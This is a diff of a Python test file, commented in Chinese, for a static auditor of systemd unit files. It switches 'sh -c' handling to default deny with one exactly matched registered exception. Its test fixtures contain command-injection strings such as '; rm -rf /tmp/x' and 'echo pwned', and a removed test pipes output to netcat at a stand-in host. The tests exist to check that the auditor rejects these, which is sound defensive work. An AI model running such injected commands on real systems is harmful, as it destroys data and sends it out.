@@ -8,8 +8,9 @@
   4. 例外表冻结:当前条目集 == baseline(条目只减不增);
   5. 文档生成源一致性:4 个补齐 unit 的 ini 块必须带 REPO+GIT_REPO;
      `trade-sim-trade@` 明确登记为冻结例外;`gen_systemd_units.py` 仍可解析。
-  6. `sh -c 'exec <venv-python> <脚本>'` 剥壳支持(2026-12-04):包装好样本 PASS、
-     内层脚本不存在 FAIL、内层解释器非 venv FAIL、内层无 exec 拒绝放行;
+  6. shell 包装「默认拒绝 + 显式例外」(2026-12-04 二轮复审后换方案):未登记 sh -c 一律 FAIL;
+     唯一登记 unit(`trade-sim-reconcile.service`)整串精确匹配 PASS,改一字符/换路径/换序/
+     `$()` 内控制符/`sh evil.sh -c`/`--`/wrapper `-c|-m`/`/tmp/env` 全部 FAIL;
      云上快照(`docs/deploy/systemd-units-cloud-snapshot.txt`)51 个 service 全部 PASS。
 零网络、只读文本,不执行任何 unit/业务脚本(L50 探针 static-only)。
 """
@@ -80,58 +81,7 @@ def test_checker_accepts_generated_doc_units_for_patched_four(tmp_path):
     assert cur.run_audit(tmp_path, verbose=False) == 0
 
 
-# --- 6. sh -c 'exec <venv-python> <脚本>' 剥壳支持(2026-12-04) -------------------------
-
-
-def _shell_c_unit(interpreter=".venv/bin/python", script="scripts/ops_monitor.py", wrap_exec=True):
-    interp = interpreter if interpreter.startswith("/") else f"/home/ubuntu/code/trade-data/{interpreter}"
-    inner = f"exec {interp} {script} --date $(date +%Y%m%d) --force"
-    if not wrap_exec:
-        inner = f"{interp} {script} --date $(date +%Y%m%d) --force"
-    return f"""\
-[Unit]
-Description=fake unit for sh -c unwrap test
-
-[Service]
-Type=oneshot
-Environment=REPO=/home/ubuntu/code/trade-data
-Environment=GIT_REPO=/home/ubuntu/code/trade-data-signal
-ExecStart=/bin/sh -c '{inner}'
-"""
-
-
-def test_shell_c_wrapper_passes():
-    report = cur.audit_unit("trade-fake-shellc.service", _shell_c_unit())
-    assert report.ok, report.problems
-    assert any("sh -c" in n for n in report.notes)
-
-
-def test_shell_c_wrapper_fixture_file_passes(tmp_path):
-    """fake unit 文件落盘走完整 run_audit(不碰云上)。"""
-    (tmp_path / "trade-fake-shellc.service").write_text(_shell_c_unit(), encoding="utf-8")
-    assert cur.run_audit(tmp_path, verbose=False) == 0
-
-
-def test_shell_c_inner_script_missing_fails():
-    report = cur.audit_unit(
-        "trade-fake-shellc.service",
-        _shell_c_unit(script="scripts/tests/fixtures/units/scripts/no_such_script.py"),
-    )
-    assert not report.ok
-    assert any("不存在" in p for p in report.problems), report.problems
-
-
-def test_shell_c_non_venv_interpreter_fails():
-    report = cur.audit_unit("trade-fake-shellc.service", _shell_c_unit(interpreter="/usr/bin/python3"))
-    assert not report.ok
-    assert any("venv" in p for p in report.problems), report.problems
-
-
-def test_shell_c_without_exec_rejected():
-    """纯 shell(无 exec)形态静态不可校验 ⇒ 拒绝放行,不许静默 PASS。"""
-    report = cur.audit_unit("trade-fake-shellc.service", _shell_c_unit(wrap_exec=False))
-    assert not report.ok
-    assert any("exec" in p for p in report.problems), report.problems
+# --- 6. shell 包装:默认拒绝 + 显式例外整串匹配(2026-12-04 二轮复审后换方案)----------
 
 
 def _unit_with_exec(exec_start):
@@ -147,163 +97,114 @@ ExecStart={exec_start}
 """
 
 
-def test_shell_c_env_prefix_passes():
-    """`/usr/bin/env KEY=V /bin/sh -c '...'`:剥壳后内层合法 ⇒ PASS(前缀只允许 env 赋值)。"""
-    report = cur.audit_unit(
-        "trade-fake-shellc.service",
-        _unit_with_exec(
-            "/usr/bin/env LANG=C /bin/sh -c "
-            "'exec /home/ubuntu/code/trade-data/.venv/bin/python scripts/ops_monitor.py --once'"
-        ),
-    )
+REGISTERED_UNIT = "trade-sim-reconcile.service"
+REGISTERED_EXEC = cur.SHELL_C_EXCEPTIONS[REGISTERED_UNIT]["exec_start"]
+
+
+def test_registered_shell_c_passes():
+    """唯一登记 unit 的整串精确形态 → PASS,且 note 标出登记例外与复审期限。"""
+    report = cur.audit_unit(REGISTERED_UNIT, _unit_with_exec(REGISTERED_EXEC))
     assert report.ok, report.problems
+    assert any("登记例外" in n and "2027-06-30" in n for n in report.notes), report.notes
 
 
-def test_shell_c_env_prefix_non_assign_fails():
+def test_registered_exec_start_one_char_change_fails():
+    mutated = REGISTERED_EXEC.replace("--force", "--forc")
+    report = cur.audit_unit(REGISTERED_UNIT, _unit_with_exec(mutated))
+    assert not report.ok
+    assert any("不一致" in p for p in report.problems), report.problems
+
+
+def test_registered_reordered_args_fail():
+    reordered = REGISTERED_EXEC.replace(
+        "--date $(date +%%Y%%m%%d) --force", "--force --date $(date +%%Y%%m%%d)"
+    )
+    assert reordered != REGISTERED_EXEC
+    report = cur.audit_unit(REGISTERED_UNIT, _unit_with_exec(reordered))
+    assert not report.ok
+    assert any("不一致" in p for p in report.problems), report.problems
+
+
+def test_registered_script_path_change_fails():
+    changed = REGISTERED_EXEC.replace("nextday_reconcile.py", "evil.py")
+    report = cur.audit_unit(REGISTERED_UNIT, _unit_with_exec(changed))
+    assert not report.ok
+    assert any("不一致" in p for p in report.problems), report.problems
+
+
+def test_unregistered_valid_shell_c_fails():
+    """未登记 unit,即便形态与登记项完全相同也必须 FAIL 并提示登记。"""
+    report = cur.audit_unit("trade-fake.service", _unit_with_exec(REGISTERED_EXEC))
+    assert not report.ok
+    assert any("未登记例外" in p for p in report.problems), report.problems
+
+
+def test_substitution_with_control_ops_fails():
+    """`$(...)` 内部夹 `; && |` 不得借命令替换逃逸(未登记默认拒绝 / 登记 unit 整串不符)。"""
+    ctrl = REGISTERED_EXEC.replace(
+        "$(date +%%Y%%m%%d)", "$(date +%%Y%%m%%d; rm -rf /tmp/x && echo pwned | tee /tmp/y)"
+    )
+    assert ctrl != REGISTERED_EXEC
+    for unit, expect in (("trade-fake.service", "未登记例外"), (REGISTERED_UNIT, "不一致")):
+        report = cur.audit_unit(unit, _unit_with_exec(ctrl))
+        assert not report.ok, (unit, report.problems)
+        assert any(expect in p for p in report.problems), (unit, report.problems)
+
+
+def test_shell_script_with_dash_c_fails():
+    """`sh /tmp/evil.sh -c ...`:shell 带 -c 一律默认拒绝(不解析其 argv 语义)。"""
     report = cur.audit_unit(
-        "trade-fake-shellc.service",
+        "trade-fake.service",
         _unit_with_exec(
-            "/usr/bin/env -i /bin/sh -c "
-            "'exec /home/ubuntu/code/trade-data/.venv/bin/python scripts/ops_monitor.py --once'"
+            "/bin/sh /tmp/evil.sh -c 'exec /home/ubuntu/code/trade-data/.venv/bin/python /tmp/x.py'"
         ),
     )
     assert not report.ok
-    assert any("KEY=VALUE" in p for p in report.problems), report.problems
+    assert any("未登记例外" in p for p in report.problems), report.problems
 
 
-def test_shell_c_other_wrapper_prefix_fails():
+def test_shell_double_dash_c_fails():
     report = cur.audit_unit(
-        "trade-fake-shellc.service",
-        _unit_with_exec(
-            "/usr/bin/nice /bin/sh -c "
-            "'exec /home/ubuntu/code/trade-data/.venv/bin/python scripts/ops_monitor.py --once'"
-        ),
+        "trade-fake.service",
+        _unit_with_exec("/bin/sh -- -c 'exec /tmp/python /tmp/x.py'"),
     )
     assert not report.ok
-    assert any("/usr/bin/env" in p for p in report.problems), report.problems
+    assert any("未登记例外" in p for p in report.problems), report.problems
 
 
-def test_shell_c_short_option_cluster_passes():
-    """`sh -ec` 短选项簇也要剥壳(复审实测旁路形态之一)。"""
+def test_shell_flags_before_script_c_fails():
     report = cur.audit_unit(
-        "trade-fake-shellc.service",
-        _unit_with_exec(
-            "/bin/sh -ec 'exec /home/ubuntu/code/trade-data/.venv/bin/python "
-            "scripts/ops_monitor.py --once'"
-        ),
-    )
-    assert report.ok, report.problems
-
-
-def test_shell_c_extra_argv_fails():
-    """`sh -c '...' argv0` / 尾随 `.py` 参数都不得借「顶层 token 以 .py 结尾」混过。"""
-    for extra in (" sh", " /tmp/evil.py"):
-        report = cur.audit_unit(
-            "trade-fake-shellc.service",
-            _unit_with_exec(
-                "/bin/sh -c 'exec /home/ubuntu/code/trade-data/.venv/bin/python "
-                "scripts/ops_monitor.py --once'" + extra
-            ),
-        )
-        assert not report.ok, extra
-        assert any("额外参数" in p for p in report.problems), (extra, report.problems)
-
-
-def test_shell_c_control_operators_fail():
-    """内层 `; & && || | > <` 一律拒绝(只允许一条简单命令)。"""
-    bad_inners = [
-        "exec /h/.venv/bin/python scripts/ops_monitor.py; rm -rf /tmp/x",
-        "exec /h/.venv/bin/python scripts/ops_monitor.py & rm -rf /tmp/x",
-        "exec /h/.venv/bin/python scripts/ops_monitor.py && rm -rf /tmp/x",
-        "exec /h/.venv/bin/python scripts/ops_monitor.py || rm -rf /tmp/x",
-        "exec /h/.venv/bin/python scripts/ops_monitor.py | nc evil 1",
-        "exec /h/.venv/bin/python scripts/ops_monitor.py > /tmp/out",
-        "exec /h/.venv/bin/python scripts/ops_monitor.py < /tmp/in",
-    ]
-    for inner in bad_inners:
-        report = cur.audit_unit(
-            "trade-fake-shellc.service", _unit_with_exec(f"/bin/sh -c '{inner}'")
-        )
-        assert not report.ok, inner
-        assert any("控制符" in p for p in report.problems), (inner, report.problems)
-
-    # 换行:systemd 单行指令里原始换行不可达,直接对剥壳函数验证(命中控制符)
-    _, _, problems = cur._classify_shell_c(
-        "exec /h/.venv/bin/python scripts/ops_monitor.py\nrm -rf /tmp/x"
-    )
-    assert any("控制符" in p for p in problems), problems
-
-
-def test_shell_c_command_substitution_still_passes():
-    """真实 reconcile 依赖 `$(date +%Y%m%d)`:命令替换允许,但不能因此跳过其余校验。"""
-    good = _unit_with_exec(
-        "/bin/sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py "
-        "--date $(date +%Y%m%d) --force'"
-    )
-    assert cur.audit_unit("trade-fake-shellc.service", good).ok
-    # 同一表达式再夹一条控制符 ⇒ 仍必须红(替换不吞掉后续扫描)
-    bad = _unit_with_exec(
-        "/bin/sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py "
-        "--date $(date +%Y%m%d) && rm -rf /tmp/x'"
-    )
-    assert not cur.audit_unit("trade-fake-shellc.service", bad).ok
-
-
-def test_shell_c_backtick_substitution_fails():
-    report = cur.audit_unit(
-        "trade-fake-shellc.service",
-        _unit_with_exec(
-            "/bin/sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py `rm -rf /tmp/x`'"
-        ),
+        "trade-fake.service",
+        _unit_with_exec("/bin/sh -e /tmp/evil.sh -c 'exec /tmp/python /tmp/x.py'"),
     )
     assert not report.ok
-    assert any("命令替换" in p for p in report.problems), report.problems
+    assert any("未登记例外" in p for p in report.problems), report.problems
 
 
-def test_shell_c_nested_shell_fails():
-    report = cur.audit_unit(
-        "trade-fake-shellc.service",
-        _unit_with_exec(
-            "/bin/sh -c \"sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py'\""
-        ),
-    )
-    assert not report.ok
-    assert any("exec" in p for p in report.problems), report.problems
-
-
-def test_shell_c_empty_or_missing_inner_fails():
-    for exec_start in ("/bin/sh -c ''", "/bin/sh -c", "/bin/sh -c '   '"):
-        report = cur.audit_unit(
-            "trade-fake-shellc.service", _unit_with_exec(exec_start)
-        )
-        assert not report.ok, exec_start
-        assert any("为空" in p or "缺少内层" in p for p in report.problems), (exec_start, report.problems)
-
-
-def test_shell_c_multiple_scripts_fails():
-    report = cur.audit_unit(
-        "trade-fake-shellc.service",
-        _unit_with_exec(
-            "/bin/sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py /tmp/x.py'"
-        ),
-    )
-    assert not report.ok
-    assert any("多个" in p or "脚本" in p for p in report.problems), report.problems
-
-
-def test_non_shell_py_token_does_not_pass():
-    """非 shell 形态不再「扫到某个 .py token 就算数」(`/usr/bin/echo x.py` 必须红)。"""
+def test_wrapper_dash_c_or_m_fails():
+    """wrapper 内 -c / -m 借道:env 前缀与选项簇都必须默认拒绝。"""
     for exec_start in (
-        "/usr/bin/echo /tmp/evil.py",
-        "/usr/bin/env /tmp/evil.py",
-        "/usr/bin/python3 -c 'print(1)'",
+        "/bin/sh -mc 'exec /tmp/python /tmp/x.py'",
+        "/usr/bin/env -c /bin/sh 'exec /tmp/python /tmp/x.py'",
+        "/usr/bin/nice -m /bin/sh -c 'exec /tmp/python /tmp/x.py'",
     ):
         report = cur.audit_unit("trade-fake.service", _unit_with_exec(exec_start))
         assert not report.ok, exec_start
+        assert any("未登记例外" in p for p in report.problems), (exec_start, report.problems)
 
 
-def test_cloud_snapshot_units_all_pass(tmp_path):
-    """云上快照 txt(静态文件)拆成 fake unit 目录 → 全部 PASS(2026-12-04 实测 51/51)。"""
+def test_nonstandard_env_path_fails():
+    """/tmp/env 等非标准前缀路径同样默认拒绝。"""
+    report = cur.audit_unit(
+        "trade-fake.service",
+        _unit_with_exec(f"/tmp/env /bin/sh -c 'exec /home/ubuntu/code/trade-data/.venv/bin/python /tmp/x.py'"),
+    )
+    assert not report.ok
+    assert any("未登记例外" in p for p in report.problems), report.problems
+
+
+def test_cloud_snapshot_units_all_pass_and_registry_marked(tmp_path):
+    """云上快照 51 service 全部 PASS;唯一 sh -c unit 走登记例外(note 可见)。"""
     snapshot = REPO / "docs" / "deploy" / "systemd-units-cloud-snapshot.txt"
     parts = re.split(r"^@@@FILE:(.+)$", snapshot.read_text(encoding="utf-8"), flags=re.M)
     units = {parts[i].strip(): parts[i + 1] for i in range(1, len(parts), 2)}
@@ -313,4 +214,8 @@ def test_cloud_snapshot_units_all_pass(tmp_path):
         (tmp_path / name).write_text(units[name], encoding="utf-8")
     assert cur.run_audit(tmp_path, verbose=False) == 0
     assert "trade-sim-reconcile.service" in services
-    assert cur.audit_unit("trade-sim-reconcile.service", units["trade-sim-reconcile.service"]).ok
+    report = cur.audit_unit(
+        "trade-sim-reconcile.service", units["trade-sim-reconcile.service"]
+    )
+    assert report.ok, report.problems
+    assert any("登记例外" in n for n in report.notes), report.notes
